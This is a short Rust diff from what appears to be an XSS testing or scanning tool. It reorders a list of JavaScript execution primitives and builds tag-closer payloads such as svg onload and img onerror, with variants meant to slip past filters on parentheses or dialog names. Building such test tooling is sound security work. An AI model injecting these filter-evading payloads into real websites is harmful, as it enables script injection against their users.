@@ -33,8 +33,8 @@ const MAX_SYNTHESIZED: usize = 64;
 /// JavaScript execution primitives, highest-preference first. Gating happens
 /// later via [`FilterProfile::allows_str`], so e.g. the backtick form survives a
 /// filter that strips `(` / `)` while the paren forms are dropped, and the
-/// last one survives a denylist on the names of the dialogs.
-pub(crate) const JS_FUNCS: &[&str] = &["alert(1)", "alert`1`", "confirm(1)", "self[`al`+`ert`](1)"];
+/// third one survives a denylist on the names of the dialogs.
+pub(crate) const JS_FUNCS: &[&str] = &["alert(1)", "alert`1`", "self[`al`+`ert`](1)", "confirm(1)"];
 
 /// A call for a filter that takes both parentheses and backticks, in script
 /// code: the thrown error reaches the handler the statement has just set.
@@ -707,7 +707,7 @@ pub(crate) fn inert_closer_payloads(closer: &str) -> Vec<String> {
     [
         ("svg onload", JS_FUNCS[0]),
         ("img src=x onerror", JS_FUNCS[1]),
-        ("svg onload", JS_FUNCS[3]),
+        ("svg onload", JS_FUNCS[2]),
     ]
     .iter()
     .map(|(tag, call)| format!("{closer}<{tag}={call} class={{CLASS}}>"))
